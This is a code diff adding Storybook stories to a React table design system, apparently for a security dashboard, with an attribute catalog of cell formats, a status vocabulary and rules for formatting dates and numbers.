+      <FormatDateTime value='2026-12-17T00:00:00' format='date' />,
+      <FormatDateTime value='2027-11-30T00:00:00' format='date' />,
+      SINGLE,
+      muted('Never'),
+      <FormatDateTime value='2026-12-15T00:00:00' format='date' />,
+      <FormatDateTime value='2026-03-01T00:00:00' format='date' />,
+      <FormatDateTime value='2025-09-30T00:00:00' format='date' />,
+    ),
+  },
+  {
+    id: 'duration',
+    name: 'Duration',
+    component: 'FormatDuration',
+    width: [96, 96, 96],
+    growth: 'fixed',
+    align: 'right',
+    cells: values(
+      <FormatDuration value={136_000} />,
+      <FormatDuration value={273_600_000} />,
+      SINGLE,
+      EMPTY,
+      <FormatDuration value={418} />,
+      <FormatDuration value={16_000} />,
+      <FormatDuration value={3_900_000} />,
+    ),
+  },
+  // Numbers
+  {
+    id: 'count',
+    name: 'Count',
+    component: 'FormatNumber',
+    width: [96, 96, 96],
+    growth: 'fixed',
+    align: 'right',
+    cells: values(
+      <FormatNumber value={664} />,
+      <FormatNumber value={1_204_551_000} />,
+      SINGLE,
+      EMPTY,
+      <FormatNumber value={0} />,
+      <FormatNumber value={3612} />,
+      <FormatNumber value={38_900} />,
+    ),
+  },
+  {
+    id: 'share',
+    name: 'Share',
+    component: "FormatNumber type='percent'",
+    width: [96, 96, 96],
+    growth: 'fixed',
+    align: 'right',
+    cells: values(
+      <FormatNumber value={12.4} type='percent' decimals={1} />,
+      <FormatNumber value={100} type='percent' decimals={1} />,
+      SINGLE,
+      EMPTY,
+      <FormatNumber value={0} type='percent' decimals={1} />,
+      <FormatNumber value={0.1} type='percent' decimals={1} />,
+      <FormatNumber value={87.5} type='percent' decimals={1} />,
+    ),
+  },
+  {
+    id: 'size',
+    name: 'Size',
+    component: "FormatNumber type='byte'",
+    width: [96, 96, 96],
+    growth: 'fixed',
+    align: 'right',
+    cells: values(
+      <FormatNumber value={4_200_000} type='byte' />,
+      <FormatNumber value={512_700_000_000} type='byte' />,
+      SINGLE,
+      EMPTY,
+      <FormatNumber value={0} type='byte' />,
+      <FormatNumber value={812} type='byte' />,
+      <FormatNumber value={1100} type='byte' />,
+    ),
+  },
+  {
+    id: 'part-of-whole',
+    name: 'Part of a whole',
+    component: "FormatNumber notation='standard'",
+    width: [140, 140, 140],
+    growth: 'fixed',
+    align: 'right',
+    cells: values(
+      partOfWhole(2475, 2475),
+      partOfWhole(12_480, 120_000),
+      SINGLE,
+      EMPTY,
+      partOfWhole(0, 12),
+      partOfWhole(3, 5),
+      partOfWhole(1, 1),
+    ),
+  },
+  {
+    id: 'quantity',
+    name: 'Quantity with a unit',
+    component: 'FormatNumber unit',
+    width: [110, 140, 190],
+    growth: 'content',
+    cells: values(
+      <FormatNumber value={8} unit='recipients' />,
+      <FormatNumber value={1204} unit='endpoints' notation='standard' />,
+      SINGLE,
+      EMPTY,
+      <FormatNumber value={1} unit='recipient' />,
+      <FormatNumber value={0} unit='nodes' />,
+      <FormatNumber value={142} unit='endpoints' />,
+    ),
+  },
+  {
+    id: 'value-caption',
+    name: 'Value with a caption',
+    component: 'Text over Text',
+    width: [110, 140, 190],
+    growth: 'content',
+    cells: values(
+      captioned('100%', '1.5k of 1.5k'),
+      captioned('99.98%', '1,204,551 of 1,204,790'),
+      SINGLE,
+      EMPTY,
+      captioned('0%', '0 of 12'),
+      captioned('87%', '870 of 1k'),
+      captioned('12', 'of 48 nodes'),
+    ),
+  },
+  {
+    id: 'counter',
+    name: 'Counter badge',
+    component: 'NumericBadge',
+    width: [96, 96, 96],
+    growth: 'fixed',
+    cells: values(
+      <NumericBadge>4</NumericBadge>,
+      <NumericBadge>99+</NumericBadge>,
+      SINGLE,
+      EMPTY,
+      <NumericBadge>1</NumericBadge>,
+      <NumericBadge>12</NumericBadge>,
+      <NumericBadge>0</NumericBadge>,
+    ),
+  },
+  {
+    id: 'delta',
+    name: 'Change',
+    component: "Badge type='text-color'",
+    width: [110, 110, 110],
+    growth: 'fixed',
+    align: 'right',
+    cells: values(
+      delta('12%', 'up'),
+      delta('1,240%', 'up'),
+      SINGLE,
+      EMPTY,
+      delta('8%', 'down'),
+      delta('0%', 'flat'),
+      delta('3%', 'up'),
+    ),
+  },
+  {
+    id: 'trend',
+    name: 'Trend',
+    component: 'MetricSparkline',
+    width: [140, 140, 140],
+    growth: 'fixed',
+    cells: values(
+      trend([6, 10, 8, 15, 12, 18, 14, 20, 17]),
+      trend([4, 5, 4, 6, 21, 7, 5, 4, 5], 'negative'),
+      SINGLE,
+      EMPTY,
+      trend([12, 12, 12, 12, 12]),
+      trend([20, 17, 18, 13, 14, 9, 10, 5, 4]),
+      trend([4, 7, 6, 12, 11, 16, 15, 20, 21]),
+    ),
+  },
+  // Yes and no
+  {
+    id: 'boolean',
+    name: 'Fact, yes or no',
+    component: 'Text',
+    width: [96, 96, 96],
+    growth: 'fixed',
+    cells: values(muted('No'), muted('No'), SINGLE, EMPTY, text('Yes'), muted('No'), text('Yes')),
+  },
+  {
+    id: 'setting',
+    name: 'Setting (rare)',
+    component: 'Switch',
+    width: [96, 96, 96],
+    growth: 'fixed',
+    cells: values(
+      toggle(true),
+      toggle(true),
+      SINGLE,
+      ALWAYS,
+      toggle(false),
+      toggle(true),
+      toggle(false),
+    ),
+  },
+  // Actions
+  {
+    id: 'row-action',
+    name: 'Row button (rare)',
+    component: "Button size='small'",
+    width: [160, 160, 160],
+    growth: 'fixed',
+    cells: values(
+      <HStack gap={8}>
+        {rowButton('Attach')}
+        {rowButton('Delete')}
+      </HStack>,
+      <HStack gap={8}>
+        {rowButton('Approve')}
+        {rowButton('Decline')}
+      </HStack>,
+      SINGLE,
+      EMPTY,
+      rowButton('Retry'),
+      rowButton('Approve'),
+      rowButton('Attach'),
+    ),
+  },
+  {
+    id: 'action-link',
+    name: 'Action link (rare)',
+    component: 'Link',
+    width: [140, 180, 240],
+    growth: 'content',
+    cells: values(
+      <Link size='md' href='#acl'>
+        Manage in IP ACL
+      </Link>,
+      <Link size='md' href='#issue' className='block truncate'>
+        Open the related security issue
+      </Link>,
+      SINGLE,
+      EMPTY,
+      <Link size='md' href='#session'>
+        View session
+      </Link>,
+      <Link size='md' href='#send'>
+        Send now
+      </Link>,
+      <Link size='md' href='#docs'>
+        Docs
+      </Link>,
+    ),
+  },
+  // Text
+  {
+    id: 'description',
+    name: 'Description',
+    component: "Text color='secondary' truncate",
+    width: [200, 280, 420],
+    growth: 'grow',
+    cells: values(
+      <Text size='sm' color='secondary' truncate>
+        Blocks known scanners
+      </Text>,
+      <Text size='sm' color='secondary' truncate>
+        Applies to every request that reaches the checkout service from outside the corporate
+        network
+      </Text>,
+      SINGLE,
+      EMPTY,
+      <Text size='sm' color='secondary' truncate>
+        Legacy rule
+      </Text>,
+      <Text size='sm' color='secondary' truncate>
+        Created by import
+      </Text>,
+      <Text size='sm' color='secondary' truncate>
+        Temporary, remove after audit
+      </Text>,
+    ),
+  },
+  {
+    id: 'condition',
+    name: 'Condition, rule',
+    component: 'Text, operator in secondary',
+    width: [240, 320, 440],
+    growth: 'content',
+    cells: values(
+      condition('/attributes/memberOf', 'contains', 'CN=SecEng,OU=Groups'),
+      condition('/attributes/memberOf', 'contains', 'CN=SecEng,OU=Groups,DC=acme,DC=com'),
+      SINGLE,
+      EMPTY,
+      condition('email', 'ends with', '@example.com'),
+      condition('source IP', 'in', '10.0.0.0/8'),
+      condition('risk', 'is', 'High'),
+    ),
+  },
+];
+
+const GROWTH_LABEL: Record<Growth, string> = {
+  fixed: 'fixed',
+  content: 'by content',
+  grow: 'grows',
+};
+
+const renderRowLabel = ({ row }: TableCellContext<CatalogRow, unknown>) => (
+  <Text size='sm' color='secondary'>
+    {row.original.label}
+  </Text>
+);
+
+const renderRowMenu = () => (
+  <DropdownMenu>
+    <DropdownMenuTrigger asChild>
+      <Button variant='ghost' color='neutral' size='small' aria-label='More'>
+        <Ellipsis />
+      </Button>
+    </DropdownMenuTrigger>
+    <DropdownMenuContent>
+      <DropdownMenuItem>
+        <DropdownMenuItemText>Edit</DropdownMenuItemText>
+      </DropdownMenuItem>
+      <DropdownMenuItem>
+        <DropdownMenuItemText>Duplicate</DropdownMenuItemText>
+      </DropdownMenuItem>
+    </DropdownMenuContent>
+  </DropdownMenu>
+);
+
+const CATALOG_COLUMNS: TableColumnDef<CatalogRow>[] = [
+  {
+    id: 'variation',
+    header: 'Value',
+    size: 140,
+    minSize: 140,
+    maxSize: 140,
+    enableSorting: false,
+    cell: renderRowLabel,
+  },
+  ...CATALOG.map(
+    (column): TableColumnDef<CatalogRow> => ({
+      id: column.id,
+      header: column.name,
+      size: column.width[1],
+      minSize: column.width[0],
+      maxSize: column.width[2],
+      enableSorting: false,
+      meta: {
+        align: column.align,
+        description: {
+          type: 'text',
+          content:
+            column.growth === 'fixed'
+              ? `${column.width[1]} · fixed`
+              : `${column.width.join(' · ')} · ${GROWTH_LABEL[column.growth]}`,
+        },
+        // The row menu belongs to the name: it shows on row hover and the name gives way.
+        ...(column.id === 'name' && { renderMenuAction: renderRowMenu }),
+      },
+      cell: ({ row }) =>
+        row.original.at === -1 ? (
+          <Code size='s' color='secondary' truncate>
+            {column.component}
+          </Code>
+        ) : (
+          column.cells[row.original.at]
+        ),
+    }),
+  ),
+];
+
+const CATALOG_PINNING = { left: ['variation'] };
+
+/**
+ * The whole catalog in one table: a column an attribute at its recommended width, a row a kind
+ * of value. Under each header: minimum, recommended and maximum width, and how the column grows.
+ * Scroll sideways.
+ */
+export const Catalog: StoryFn = () => (
+  <Page name='catalog' fullSize fixedHeight data-testid='catalog-page'>
+    <PageContent>
+      <Table
+        aria-label='Attribute catalog'
+        data={CATALOG_ROWS}
+        columns={CATALOG_COLUMNS}
+        getRowId={getId}
+        columnPinning={CATALOG_PINNING}
+        stretch={false}
+        data-testid='catalog-table'
+      />
+    </PageContent>
+  </Page>
+);
+
+interface StatusWord {
+  id: string;
+  label: string;
+  color: StatusColor;
+  /** A person has to act: an icon takes the place of the dot. */
+  icon?: boolean;
+  meaning: string;
+  replaces: string;
+}
+
+const STATUS_WORDS: StatusWord[] = [
+  {
+    id: 'active',
+    label: 'Active',
+    color: 'green',
+    meaning: 'An object lives and works: a user, a service account, a channel, an integration.',
+    replaces: 'Connected, Online, Working',
+  },
+  {
+    id: 'deactivated',
+    label: 'Deactivated',
+    color: 'gray',
+    meaning: 'A person switched the object off.',
+    replaces: 'Inactive, Suspended',
+  },
+  {
+    id: 'enabled',
+    label: 'Enabled',
+    color: 'green',
+    meaning: 'A rule or a setting is on.',
+    replaces: 'On',
+  },
+  {
+    id: 'disabled',
+    label: 'Disabled',
+    color: 'gray',
+    meaning: 'A rule or a setting is off.',
+    replaces: 'Off, Paused',
+  },
+  {
+    id: 'pending',
+    label: 'Pending',
+    color: 'yellow',
+    meaning: "Waiting for someone else's step: an invitation, a confirmation.",
+    replaces: 'Invited, Waiting, Not verified',
+  },
+  {
+    id: 'in-progress',
+    label: 'In progress',
+    color: 'blue',
+    meaning: 'Work is running right now.',
+    replaces: 'Running, Processing, Scanning, Deploying',
+  },
+  {
+    id: 'completed',
+    label: 'Completed',
+    color: 'green',
+    meaning: 'Work ended well.',
+    replaces: 'Done, Finished, Success',
+  },
+  {
+    id: 'failed',
+    label: 'Failed',
+    color: 'red',
+    meaning: 'Work ended with an error.',
+    replaces: 'Error, Unsuccessful',
+  },
+  {
+    id: 'needs-attention',
+    label: 'Needs attention',
+    color: 'yellow',
+    icon: true,
+    meaning: 'It works, but a person has to step in.',
+    replaces: 'Warning, Degraded, Expiring',
+  },
+  {
+    id: 'blocked',
+    label: 'Blocked',
+    color: 'red',
+    meaning: 'An attack or a request was stopped.',
+    replaces: '',
+  },
+  {
+    id: 'monitored',
+    label: 'Monitored',
+    color: 'yellow',
+    meaning: 'An attack was seen and not stopped.',
+    replaces: 'Detected, Not blocked, Passed',
+  },
+  {
+    id: 'open',
+    label: 'Open',
+    color: 'red',
+    meaning: 'A problem is not solved.',
+    replaces: 'New, Unresolved',
+  },
+  {
+    id: 'closed',
+    label: 'Closed',
+    color: 'gray',
+    meaning: 'A problem is closed; the reason is in a tooltip.',
+    replaces: 'Fixed, Resolved, Ignored',
+  },
+  {
+    id: 'unused',
+    label: 'Unused',
+    color: 'gray',
+    meaning: 'The object exists and gets no traffic.',
+    replaces: 'Stale, Orphan, Idle',
+  },
+  {
+    id: 'expired',
+    label: 'Expired',
+    color: 'gray',
+    meaning: 'Its term has run out.',
+    replaces: 'Outdated, Invalid',
+  },
+  {
+    id: 'no-data',
+    label: 'No data',
+    color: 'gray',
+    meaning: 'The object reports nothing, so its state is unknown.',
+    replaces: 'Not reporting, Unknown, Offline',
+  },
+];
+
+/**
+ * The status vocabulary: one word a state, one color a meaning. Every status has a leading
+ * mark: the dot, or an icon when a person has to act.
+ */
+export const Statuses: StoryFn = () => {
+  const renderStatus = ({ row }: TableCellContext<StatusWord, unknown>) =>
+    row.original.icon
+      ? attention(row.original.label, row.original.color)
+      : status(row.original.label, row.original.color);
+
+  const renderMeaning = ({ row }: TableCellContext<StatusWord, unknown>) => (
+    <Text size='sm' truncate>
+      {row.original.meaning}
+    </Text>
+  );
+
+  const renderReplaces = ({ row }: TableCellContext<StatusWord, unknown>) =>
+    row.original.replaces ? (
+      <Text size='sm' color='secondary' truncate>
+        {row.original.replaces}
+      </Text>
+    ) : (
+      EMPTY
+    );
+
+  const columns: TableColumnDef<StatusWord>[] = [
+    {
+      accessorKey: 'label',
+      header: 'Status',
+      size: 160,
+      minSize: 160,
+      maxSize: 160,
+      enableSorting: false,
+      cell: renderStatus,
+    },
+    {
+      accessorKey: 'meaning',
+      header: 'Means',
+      size: 520,
+      minSize: 320,
+      maxSize: 640,
+      enableSorting: false,
+      cell: renderMeaning,
+    },
+    {
+      accessorKey: 'replaces',
+      header: 'Use it in place of',
+      size: 320,
+      minSize: 200,
+      maxSize: 420,
+      enableSorting: false,
+      cell: renderReplaces,
+    },
+  ];
+
+  return (
+    <Page name='statuses' fullSize fixedHeight data-testid='statuses-page'>
+      <PageContent>
+        <Table
+          aria-label='Status vocabulary'
+          data={STATUS_WORDS}
+          columns={columns}
+          getRowId={getId}
+          stretch={false}
+          data-testid='statuses-table'
+        />
+      </PageContent>
+    </Page>
+  );
+};
+
+interface FormatRule {
+  id: string;
+  question: string;
+  example: ReactNode;
+  rule: string;
+}
+
+const FORMAT_RULES: FormatRule[] = [
+  {
+    id: 'recency',
+    question: 'How long ago?',
+    example: <FormatDateTime value='2026-11-22T10:00:00' />,
+    rule: 'Last seen, Updated, Last active. Relative; the exact moment is in the tooltip.',
+  },
+  {
+    id: 'moment',
+    question: 'At what exact moment?',
+    example: <FormatDateTime value='2026-12-14T10:31:39' format='datetime' layout='inline' />,
+    rule: 'Attacks, logs, change history. Date and time on one line.',
+  },
+  {
+    id: 'day',
+    question: 'What day?',
+    example: <FormatDateTime value='2027-03-01T00:00:00' format='date' />,
+    rule: 'Created, Expires. A future date is never relative.',
+  },
+  {
+    id: 'duration',
+    question: 'How long did it take?',
+    example: <FormatDuration value={136_000} />,
+    rule: 'The two largest units.',
+  },
+  {
+    id: 'count',
+    question: 'How many, roughly?',
+    example: <FormatNumber value={59_614} />,
+    rule: 'Whole to 999, short from 1,000. The exact figure is in the tooltip.',
+  },
+  {
+    id: 'exact',
+    question: 'How many, exactly?',
+    example: partOfWhole(2475, 2475),
+    rule: 'Limits, billing, a part of a whole: every digit, with separators.',
+  },
+  {
+    id: 'label',
+    question: 'A number that is a name',
+    example: <Code size='m'>8443</Code>,
+    rule: 'An ID, a port, a year or a response code is never shortened or right-aligned.',
+  },
+  {
+    id: 'empty',
+    question: 'No value, not applicable',
+    example: EMPTY,
+    rule: 'One em dash in secondary text. Never "N/A", "None" or "Unknown".',
+  },
+  {
+    id: 'absence',
+    question: 'Absence is the answer',
+    example: muted('Never'),
+    rule: 'A muted word: "Never", "None", "No".',
+  },
+  {
+    id: 'zero',
+    question: 'Zero',
+    example: <FormatNumber value={0} />,
+    rule: 'Zero is a value. It is written as 0, never as a dash.',
+  },
+];
+
+/** Which format answers which question: dates, numbers and the three kinds of nothing. */
+export const Formats: StoryFn = () => {
+  const renderQuestion = ({ row }: TableCellContext<FormatRule, unknown>) => (
+    <Text size='sm' truncate>
+      {row.original.question}
+    </Text>
+  );
+
+  const renderExample = ({ row }: TableCellContext<FormatRule, unknown>) => row.original.example;
+
+  const renderRule = ({ row }: TableCellContext<FormatRule, unknown>) => (
+    <Text size='sm' color='secondary' truncate>
+      {row.original.rule}
+    </Text>
+  );
+
+  const columns: TableColumnDef<FormatRule>[] = [
+    {
+      accessorKey: 'question',
+      header: 'The column answers',
+      size: 240,
+      minSize: 200,
+      maxSize: 320,
+      enableSorting: false,
+      cell: renderQuestion,
+    },
+    {
+      id: 'example',
+      header: 'Cell',
+      size: 220,
+      minSize: 180,
+      maxSize: 280,
+      enableSorting: false,
+      cell: renderExample,
+    },
+    {
+      accessorKey: 'rule',
+      header: 'Rule',
+      size: 520,
+      minSize: 320,
+      maxSize: 640,
+      enableSorting: false,
+      cell: renderRule,
+    },
+  ];
+
+  return (
+    <Page name='formats' fullSize fixedHeight data-testid='formats-page'>
+      <PageContent>
+        <Table
+          aria-label='Formats'
+          data={FORMAT_RULES}
+          columns={columns}
+          getRowId={getId}
+          stretch={false}
+          data-testid='formats-table'
         />
       </PageContent>
     </Page>
